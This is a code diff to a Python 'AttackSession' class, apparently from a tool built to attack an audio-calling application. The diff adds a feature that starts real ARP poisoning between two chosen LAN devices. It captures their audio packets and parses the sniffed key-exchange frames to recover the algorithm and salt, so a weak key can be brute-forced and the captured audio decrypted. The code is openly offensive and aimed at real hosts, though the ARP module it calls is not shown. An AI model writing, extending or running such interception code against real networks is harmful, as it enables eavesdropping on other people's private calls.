@@ -21,7 +21,7 @@ import uuid
 
 import sounddevice as sd
 
-from core.net import sim_network
+from core.net import arp_mitm, sim_network
 from core.net.audio_io import (BYTES_PER_PACKET, CHANNELS, DTYPE, FRAMES_PER_PACKET,
                                HEADER, SAMPLE_RATE, make_audio_socket)
 from core.net.transport import Channel
@@ -199,6 +199,8 @@ class AttackSession:
 
         self.playback = queue.Queue(maxsize=20)
         self.speaker = None
+
+        self.mitm = None                        # real ARP MITM, when running
 
         self.server, self.control_port = connection.open_listening_port()
         self.discovery = connection.start_discovery(self.instance_id)
@@ -402,6 +404,72 @@ class AttackSession:
         key-exchange phase instead of relaying it verbatim."""
         self.arm_spoof = bool(on)
 
+    # -------------------------------------------- REAL ARP man-in-the-middle
+    def real_mitm_readiness(self):
+        """Human string: 'ready', or why the real attack can't run."""
+        return arp_mitm.readiness()
+
+    def real_mitm_running(self):
+        return self.mitm is not None
+
+    def start_real_mitm(self, victim_a_ip, victim_b_ip):
+        """Start REAL ARP poisoning between two LAN devices. Captured audio
+        packets feed the brute-force buffer. Returns True on success."""
+        if self.mitm is not None:
+            self.log("real MITM already running"); return False
+        if victim_a_ip == victim_b_ip or not victim_a_ip or not victim_b_ip:
+            self.log("pick two different devices to intercept between"); return False
+        try:
+            m = arp_mitm.ArpMitm(victim_a_ip, victim_b_ip, on_log=self.log,
+                                 on_packet=self._captured.append,
+                                 on_control=self._observe_sniffed_control)
+            m.start()
+        except Exception as e:
+            self.log(f"real MITM failed: {e}")
+            return False
+        self.mitm = m
+        self.log(f"REAL ARP MITM active: {victim_a_ip} <-> {victim_b_ip} "
+                 f"(capturing; brute-force a weak key from the capture)")
+        return True
+
+    def stop_real_mitm(self):
+        if self.mitm is None:
+            return
+        try:
+            self.mitm.stop()
+        except Exception as e:
+            self.log(f"error stopping MITM: {e}")
+        self.mitm = None
+
+    def _observe_sniffed_control(self, tcp_payload):
+        """A raw TCP payload sniffed off the ARP-poisoned control channel. The
+        control protocol is length-prefixed frames (4-byte big-endian length +
+        JSON); pull each frame out and feed it to _observe_control, which picks
+        up the clear algo + salt so a brute force uses the right parameters."""
+        for frame in self._unframe(tcp_payload):
+            try:
+                self._observe_control(frame)
+            except Exception:
+                pass
+
+    @staticmethod
+    def _unframe(payload):
+        """Yield candidate frame bodies from a length-prefixed TCP payload. Also
+        yields the whole payload as a fallback (a segment may not align to a
+        frame boundary); _observe_control ignores anything that isn't the
+        key-exchange JSON."""
+        frames = []
+        i, n = 0, len(payload)
+        while i + 4 <= n:
+            length = int.from_bytes(payload[i:i + 4], "big")
+            if 0 < length <= 4096 and i + 4 + length <= n:
+                frames.append(payload[i + 4:i + 4 + length])
+                i += 4 + length
+            else:
+                break
+        frames.append(payload)
+        return frames
+
     def _observe_control(self, data):
         """Sniff a relayed control frame: if it is the key-exchange JSON (carries
         a clear algo + base64 salt), remember them and mirror them into the crypto
@@ -522,6 +590,7 @@ class AttackSession:
             self.events.put(("log", f"⚠ {message}"))
 
     def close(self):
+        self.stop_real_mitm()
         with self.lock:
             s = self.session
         if s is not None:
